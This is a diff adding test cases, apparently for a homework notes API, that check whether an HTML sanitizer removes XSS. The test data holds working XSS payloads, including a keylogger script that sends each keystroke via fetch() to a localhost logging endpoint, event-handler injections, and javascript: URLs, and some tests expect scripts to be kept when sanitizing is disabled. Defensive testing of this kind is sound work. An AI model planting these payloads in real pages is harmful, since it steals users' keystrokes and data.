@@ -839,3 +839,450 @@ describe('Backend Error Handling - README Requirements', () => {
     });
   });
 });
+
+describe('Rich Notes and XSS Security Tests - HW4', () => {
+  describe('Rich HTML Content Support', () => {
+    it('should accept HTML content in note creation', async () => {
+      const htmlContent = '<b>Bold text</b> and <i>italic text</i> with <img src="test.jpg" alt="test">';
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Rich HTML Note',
+          content: 'Plain text content',
+          htmlContent: htmlContent,
+          author: { name: 'John Doe', email: 'john@example.com' }
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body).toHaveProperty('htmlContent');
+      expect(response.body.htmlContent).toContain('<b>');
+      expect(response.body.htmlContent).toContain('<i>');
+    });
+
+    it('should preserve safe HTML tags when sanitizer is enabled', async () => {
+      const safeHtml = '<p>This is a <b>bold</b> and <i>italic</i> text with <u>underline</u></p>';
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Safe HTML Note',
+          content: 'Plain text',
+          htmlContent: safeHtml,
+          author: { name: 'Test User', email: 'test@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).toContain('<p>');
+      expect(response.body.htmlContent).toContain('<b>');
+      expect(response.body.htmlContent).toContain('<i>');
+      expect(response.body.htmlContent).toContain('<u>');
+    });
+
+    it('should remove dangerous script tags when sanitizer is enabled', async () => {
+      const maliciousHtml = '<p>Normal content</p><script>alert("XSS")</script><b>More content</b>';
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Malicious Script Note',
+          content: 'Plain text',
+          htmlContent: maliciousHtml,
+          author: { name: 'Test User', email: 'test@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).not.toContain('<script>');
+      expect(response.body.htmlContent).not.toContain('alert("XSS")');
+      expect(response.body.htmlContent).toContain('<p>Normal content</p>');
+      expect(response.body.htmlContent).toContain('<b>More content</b>');
+    });
+
+    it('should remove dangerous event handlers when sanitizer is enabled', async () => {
+      const maliciousHtml = '<img src="test.jpg" onerror="alert(\'XSS\')" alt="test"><p onclick="malicious()">Click me</p>';
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Event Handler Attack',
+          content: 'Plain text',
+          htmlContent: maliciousHtml,
+          author: { name: 'Test User', email: 'test@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).not.toContain('onerror');
+      expect(response.body.htmlContent).not.toContain('onclick');
+      expect(response.body.htmlContent).not.toContain('alert');
+      expect(response.body.htmlContent).toContain('<img');
+      expect(response.body.htmlContent).toContain('<p>');
+    });
+
+    it('should preserve HTML content when sanitizer is disabled', async () => {
+      const htmlWithScript = '<p>Content</p><script>console.log("test")</script>';
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Unsanitized Note',
+          content: 'Plain text',
+          htmlContent: htmlWithScript,
+          author: { name: 'Test User', email: 'test@example.com' },
+          sanitize: false
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).toContain('<script>');
+      expect(response.body.htmlContent).toContain('console.log("test")');
+    });
+
+    it('should handle complex XSS payloads when sanitizer is enabled', async () => {
+      const complexXSS = `
+        <div>
+          <p>Normal content</p>
+          <img src="x" onerror="fetch('http://localhost:8000/log', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({key: 'test', timestamp: Date.now()})
+          })">
+          <script>
+            document.addEventListener('keydown', function(e) {
+              fetch('http://localhost:8000/log', {
+                method: 'POST',
+                body: JSON.stringify({key: e.key, timestamp: Date.now()})
+              });
+            });
+          </script>
+        </div>
+      `;
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Complex XSS Test',
+          content: 'Plain text',
+          htmlContent: complexXSS,
+          author: { name: 'Test User', email: 'test@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).not.toContain('<script>');
+      expect(response.body.htmlContent).not.toContain('onerror');
+      expect(response.body.htmlContent).not.toContain('fetch');
+      expect(response.body.htmlContent).not.toContain('addEventListener');
+      expect(response.body.htmlContent).toContain('<div>');
+      expect(response.body.htmlContent).toContain('<p>Normal content</p>');
+    });
+  });
+
+  describe('Note Update with Rich Content', () => {
+    it('should sanitize HTML content when updating notes', async () => {
+      // First create a note
+      const createResponse = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Original Note',
+          content: 'Original content',
+          htmlContent: '<p>Original HTML</p>',
+          author: { name: 'Test User', email: 'test@example.com' }
+        });
+      
+      const noteId = createResponse.body._id;
+      
+      // Update with malicious HTML
+      const maliciousUpdate = '<p>Updated content</p><script>alert("Updated XSS")</script>';
+      
+      const updateResponse = await request(app)
+        .put(`/api/notes/${noteId}`)
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Updated Note',
+          content: 'Updated plain text',
+          htmlContent: maliciousUpdate,
+          author: { name: 'Test User', email: 'test@example.com' },
+          sanitize: true
+        });
+      
+      expect(updateResponse.status).toBe(200);
+      expect(updateResponse.body.htmlContent).not.toContain('<script>');
+      expect(updateResponse.body.htmlContent).not.toContain('alert');
+      expect(updateResponse.body.htmlContent).toContain('<p>Updated content</p>');
+    });
+
+    it('should preserve malicious content when sanitizer is disabled on update', async () => {
+      // First create a note
+      const createResponse = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Original Note',
+          content: 'Original content',
+          htmlContent: '<p>Original HTML</p>',
+          author: { name: 'Test User', email: 'test@example.com' }
+        });
+      
+      const noteId = createResponse.body._id;
+      
+      // Update with script when sanitizer is off
+      const scriptContent = '<p>Content</p><script>alert("XSS in update")</script>';
+      
+      const updateResponse = await request(app)
+        .put(`/api/notes/${noteId}`)
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Updated Note',
+          content: 'Updated plain text',
+          htmlContent: scriptContent,
+          author: { name: 'Test User', email: 'test@example.com' },
+          sanitize: false
+        });
+      
+      expect(updateResponse.status).toBe(200);
+      expect(updateResponse.body.htmlContent).toContain('<script>');
+      expect(updateResponse.body.htmlContent).toContain('alert("XSS in update")');
+    });
+  });
+
+  describe('Keylogger Payload Tests', () => {
+    it('should block keylogger script when sanitizer is enabled', async () => {
+      const keyloggerPayload = `
+        <p>Innocent content</p>
+        <script>
+          document.addEventListener('keydown', function(e) {
+            fetch('http://localhost:8000/log', {
+              method: 'POST',
+              headers: {'Content-Type': 'application/json'},
+              body: JSON.stringify({
+                key: e.key,
+                timestamp: Date.now(),
+                page: window.location.href
+              })
+            });
+          });
+        </script>
+      `;
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Keylogger Test',
+          content: 'Plain text',
+          htmlContent: keyloggerPayload,
+          author: { name: 'Attacker', email: 'attacker@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).not.toContain('<script>');
+      expect(response.body.htmlContent).not.toContain('addEventListener');
+      expect(response.body.htmlContent).not.toContain('keydown');
+      expect(response.body.htmlContent).not.toContain('fetch');
+      expect(response.body.htmlContent).toContain('<p>Innocent content</p>');
+    });
+
+    it('should preserve keylogger script when sanitizer is disabled', async () => {
+      const keyloggerPayload = `
+        <p>Content with keylogger</p>
+        <script>
+          document.addEventListener('keydown', function(e) {
+            fetch('http://localhost:8000/log', {
+              method: 'POST',
+              headers: {'Content-Type': 'application/json'},
+              body: JSON.stringify({key: e.key})
+            });
+          });
+        </script>
+      `;
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Vulnerable Note',
+          content: 'Plain text',
+          htmlContent: keyloggerPayload,
+          author: { name: 'User', email: 'user@example.com' },
+          sanitize: false
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).toContain('<script>');
+      expect(response.body.htmlContent).toContain('addEventListener');
+      expect(response.body.htmlContent).toContain('keydown');
+      expect(response.body.htmlContent).toContain('fetch');
+    });
+
+    it('should block alternative XSS vectors when sanitizer is enabled', async () => {
+      const alternativeXSS = `
+        <img src="invalid" onerror="
+          var script = document.createElement('script');
+          script.innerHTML = 'document.addEventListener(\\\'keydown\\\', function(e) { fetch(\\\'http://localhost:8000/log\\\', { method: \\\'POST\\\', body: JSON.stringify({key: e.key}) }); });';
+          document.head.appendChild(script);
+        ">
+        <div onclick="fetch('http://localhost:8000/log', {method: 'POST', body: JSON.stringify({clicked: true})})">Click me</div>
+      `;
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Alternative XSS',
+          content: 'Plain text',
+          htmlContent: alternativeXSS,
+          author: { name: 'User', email: 'user@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).not.toContain('onerror');
+      expect(response.body.htmlContent).not.toContain('onclick');
+      expect(response.body.htmlContent).not.toContain('createElement');
+      expect(response.body.htmlContent).not.toContain('addEventListener');
+      expect(response.body.htmlContent).not.toContain('fetch');
+    });
+  });
+
+  describe('Sanitizer Configuration Tests', () => {
+    it('should default to sanitization when sanitize parameter is not provided', async () => {
+      const maliciousHtml = '<p>Content</p><script>alert("default")</script>';
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Default Sanitization',
+          content: 'Plain text',
+          htmlContent: maliciousHtml,
+          author: { name: 'User', email: 'user@example.com' }
+          // No sanitize parameter
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).not.toContain('<script>');
+      expect(response.body.htmlContent).not.toContain('alert');
+    });
+
+    it('should handle empty HTML content gracefully', async () => {
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Empty HTML',
+          content: 'Just plain text',
+          htmlContent: '',
+          author: { name: 'User', email: 'user@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).toBe('');
+    });
+
+    it('should handle null HTML content gracefully', async () => {
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Null HTML',
+          content: 'Just plain text',
+          htmlContent: null,
+          author: { name: 'User', email: 'user@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).toBe('Just plain text'); // Should default to content
+    });
+  });
+
+  describe('XSS Attack Vectors Prevention', () => {
+    it('should block javascript: URLs in attributes', async () => {
+      const jsUrlAttack = '<a href="javascript:alert(\'XSS\')">Click me</a><img src="javascript:alert(\'XSS\')">';
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'JavaScript URL Attack',
+          content: 'Plain text',
+          htmlContent: jsUrlAttack,
+          author: { name: 'User', email: 'user@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).not.toContain('javascript:');
+      expect(response.body.htmlContent).toContain('blocked:');
+    });
+
+    it('should block data: URLs that could contain XSS', async () => {
+      const dataUrlAttack = '<img src="data:text/html,<script>alert(\'XSS\')</script">';
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Data URL Attack',
+          content: 'Plain text',
+          htmlContent: dataUrlAttack,
+          author: { name: 'User', email: 'user@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      expect(response.body.htmlContent).not.toContain('data:');
+      expect(response.body.htmlContent).toContain('blocked:');
+    });
+
+    it('should preserve allowed tags and attributes while blocking dangerous ones', async () => {
+      const mixedContent = `
+        <p>Safe paragraph</p>
+        <b>Bold text</b>
+        <i>Italic text</i>
+        <a href="https://example.com" target="_blank">Safe link</a>
+        <img src="image.jpg" alt="Safe image">
+        <script>alert("dangerous")</script>
+        <div onclick="dangerous()">Dangerous div</div>
+        <span onmouseover="alert('hover')">Dangerous span</span>
+      `;
+      
+      const response = await request(app)
+        .post('/api/notes')
+        .set('Authorization', `Bearer ${authToken}`)
+        .send({
+          title: 'Mixed Content',
+          content: 'Plain text',
+          htmlContent: mixedContent,
+          author: { name: 'User', email: 'user@example.com' },
+          sanitize: true
+        });
+      
+      expect(response.status).toBe(201);
+      // Should preserve safe content
+      expect(response.body.htmlContent).toContain('<p>Safe paragraph</p>');
+      expect(response.body.htmlContent).toContain('<b>Bold text</b>');
+      expect(response.body.htmlContent).toContain('<i>Italic text</i>');
+      expect(response.body.htmlContent).toContain('href="https://example.com"');
+      expect(response.body.htmlContent).toContain('target="_blank"');
+      expect(response.body.htmlContent).toContain('alt="Safe image"');
+      
+      // Should remove dangerous content
+      expect(response.body.htmlContent).not.toContain('<script>');
+      expect(response.body.htmlContent).not.toContain('onclick');
+      expect(response.body.htmlContent).not.toContain('onmouseover');
+      expect(response.body.htmlContent).not.toContain('alert');
+    });
+  });
+});
